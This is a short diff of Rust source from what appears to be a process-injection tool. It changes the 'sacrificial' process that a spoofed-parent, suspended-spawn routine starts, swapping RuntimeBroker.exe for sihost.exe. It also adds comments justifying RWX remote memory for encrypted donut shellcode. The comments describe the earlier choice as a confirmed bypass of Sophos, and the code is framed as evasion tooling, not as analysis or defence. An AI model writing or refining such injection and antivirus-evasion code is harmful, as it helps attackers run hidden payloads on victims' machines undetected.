@@ -68,9 +68,9 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
         let mut pi: PROCESS_INFORMATION = std::mem::zeroed();
 
         // ── Step 4: Spawn sacrificial process (suspended, spoofed parent) ────
-        // RuntimeBroker.exe — trusted Windows process, blends into normal
-        // process tree under explorer.exe, confirmed bypass on Sophos.
-        let mut target_path = to_wide_null("C:\\Windows\\System32\\RuntimeBroker.exe");
+        // sihost.exe — Shell Infrastructure Host. Runs per user session,
+        // not a COM surrogate, no ACG/dynamic code policy restrictions.
+        let mut target_path = to_wide_null("C:\\Windows\\System32\\sihost.exe");
 
         CreateProcessW(
             None,
@@ -89,6 +89,10 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
         .map_err(|e| format!("CreateProcessW failed: {e}"))?;
 
         // ── Step 5: Allocate RWX memory in the remote process ─────────────────
+        // donut shellcode with -e 3 (encrypted) self-modifies at startup to
+        // decrypt itself — it requires write access during execution. RW→RX
+        // promotion breaks this. RWX is unavoidable until a non-self-modifying
+        // shellcode format replaces donut.
         let remote_mem = VirtualAllocEx(
             pi.hProcess,
             None,
